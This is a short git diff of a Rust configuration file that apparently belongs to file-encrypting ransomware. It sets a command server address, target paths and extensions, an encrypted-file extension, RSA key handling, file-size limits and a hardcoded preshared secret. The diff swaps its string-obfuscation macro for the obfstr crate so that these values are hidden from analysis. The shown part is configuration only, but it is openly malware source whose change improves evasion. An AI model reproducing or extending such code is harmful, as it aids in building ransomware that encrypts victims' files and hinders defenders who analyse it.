@@ -1,10 +1,12 @@
 use std::{path::PathBuf, sync::LazyLock};
 
+use obfstr::obfstring;
+
 /// Remote server port \[required\]
 pub(crate) const SERVER_PORT: u16 = 3000;
 
 /// Remote server IP address or hostname \[required\]
-pub(crate) static SERVER_FQDN: LazyLock<String> = LazyLock::new(|| lc!("127.0.0.1"));
+pub(crate) static SERVER_FQDN: LazyLock<String> = LazyLock::new(|| obfstring!("127.0.0.1"));
 
 /// Filesystem paths to target \[required\]
 pub(crate) static ALLOWLIST_PATHS: LazyLock<Vec<PathBuf>> = LazyLock::new(|| {
@@ -37,7 +39,8 @@ pub(crate) static ALLOWLIST_EXTENSIONS: LazyLock<Vec<String>> = LazyLock::new(||
 pub(crate) static BLOCKLIST_EXTENSIONS: LazyLock<Option<Vec<String>>> = LazyLock::new(|| None);
 
 /// Extension used for encrypted files \[required\]
-pub(crate) static ENCRYPTED_EXTENSION: LazyLock<String> = LazyLock::new(|| lc!("chacha20poly1305"));
+pub(crate) static ENCRYPTED_EXTENSION: LazyLock<String> =
+    LazyLock::new(|| obfstring!("xchacha20poly1305"));
 
 /// Whether to save RSA public key to disk \[required\]
 pub(crate) const SAVE_PUBLIC_KEY_TO_DISK: bool = true;
@@ -88,5 +91,6 @@ pub(crate) const JITTER_TIME: u32 = 0;
 pub(crate) const MAX_ENCRYPT_FILE_BYTES: u64 = 256 * 1024 * 1024;
 
 /// Secret used to validate web requests \[required\]
-pub(crate) static PRESHARED_SECRET: LazyLock<String> =
-    LazyLock::new(|| lc!("gEFPsWMHEjdbBccgFKAFwdYwD98mH6cn7mmVwVgS8Vq4EUNocCwh3wLHrEVA7RzS"));
+pub(crate) static PRESHARED_SECRET: LazyLock<String> = LazyLock::new(|| {
+    obfstring!("gEFPsWMHEjdbBccgFKAFwdYwD98mH6cn7mmVwVgS8Vq4EUNocCwh3wLHrEVA7RzS")
+});
